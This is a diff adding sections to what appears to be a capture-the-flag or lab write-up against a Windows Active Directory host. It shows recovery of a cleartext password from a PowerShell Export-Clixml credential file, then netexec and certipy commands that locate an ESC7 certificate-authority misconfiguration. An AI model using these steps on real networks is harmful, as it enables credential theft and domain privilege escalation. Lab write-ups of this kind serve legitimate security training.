@@ -300,7 +300,100 @@ nxc smb carbon.standalone.stf -u users.txt -p 'RMysterio1' --continue-on-success
 
 ## SSH Access
 
+- With SSH access to the target as `marat.kislev`, the first thing we did was to list the privileges of this user.
+
+```
+ssh marat.kiselev@carbon.standalone.stf
+whoami /priv
+```
+
+![SSH access as marat.kiselev](./10.png)
+
+- During enumeration, the file `C:\Users\marat.kiselev\Documents\creds_for_scripts.xml` was found in this user's
+home directory.
+
+```
+standoff\marat.kiselev@CARBON C:\Users\marat.kiselev>dir Documents
+ Volume in drive C has no label.
+ Volume Serial Number is 8E83-DC1B
+
+ Directory of C:\Users\marat.kiselev\Documents
+
+31.07.2024  21:59    <DIR>          .
+31.07.2024  16:57    <DIR>          ..
+31.07.2024  17:40             1 568 creds_for_scripts.xml
+```
+
+```xml
+<Objs Version="1.1.0.1" xmlns="http://schemas.microsoft.com/powershell/2004/04">
+  <Obj RefId="0">
+    <TN RefId="0">
+      <T>System.Management.Automation.PSCredential</T>
+      <T>System.Object</T>
+    </TN>
+    <ToString>System.Management.Automation.PSCredential</ToString>
+    <Props>
+      <S N="UserName">emma.shutova@standoff.stf</S>
+      <SS N="Password">01000000d08c9ddf0115d1118c7a00c04fc297eb01000000fd44c554a2d9fb4e8bcea694b5d37c8c0000000002000000000003660000c000000010000000acba5344f69597c849ec2ebd18d798850000000004800000a0000000100000009012e98870c4258b95cbfd7eb33e57893000000078f99006e86c8cb47cc2ff896457e6ddbdc5301705754a4edcb59c11c1e97609ee0f1214268579bf3d26f9bc157d53a5140000004163fe59cacc857e14bdd755d46a715f272d3485</SS>
+    </Props>
+  </Obj>
+</Objs>
+```
+
+- This file seems to have been created by the `Export-Clixml` command, used when we need to export the credentials
+of an account into a file which a script can import using the `Import-Clixml` command.
+- The clixml format is an xml format used by Microsoft for storing deeply nested powershell objects into XML.
+- By using the `Import-Clixml` command, we can recover back the cleartext credentials of the account associated to file.
+
+```powershell
+$Credential = Import-Clixml -Path ".\Documents\creds_for_scripts.xml"
+```
+
+```powershell
+[PSCustomObject]@{
+	Username = $Credential.GetNetworkCredential().username
+	Password = $Credential.GetNetworkCredential().password
+}
+```
+
+![Recover credentials from clixml file](./11.png)
+
+- Through this process, the credential for the account `emma.shutova` was obtained.
+
+```
+emma.shutova@standoff.stf:89-news-MOSCOW-wire-13
+```
+
 ## Recon in AD domain
+
+- During reconnaissance on the AD domain using the tool `netexec`, the presence of a PKI Infrastructure was
+detected.
+- This suggests that the server also acts as Certificate Authority. This is thanks to the presence of the Active Directory Certificate Service (ADCS).
+
+```
+nxc ldap 10.124.249.4 -u marat.kiselev -p 'RMysterio1' -M adcs
+```
+
+![Detection of PKI enrollment server on target](./12.png)
+
+- This prompted us to search for misconfigurations in the AD CS service using `certipy-ad`.
+
+```
+pip install certipy-ad
+```
+
+- Using the `emma.shutova` account, we searched for AD CS misconfigurations on the target.
+
+```
+certipy find -u emma.shutova -p '89-news-MOSCOW-wire-13' -target 10.124.249.4 -text -vulnerable
+```
+
+![Certipy detected ESC7 misconfiguration](./13.png)
+
+- Certipy reported the presence of ESC7 vulnerability, which is a situation of overly permissive access
+controls on a Certificate Authority (`ManageCA` and `ManageCertificates`) potentially leading to
+privilege escalation or full domain compromise.
+
 
 ## Exploiting ESC7 AD CS.
 
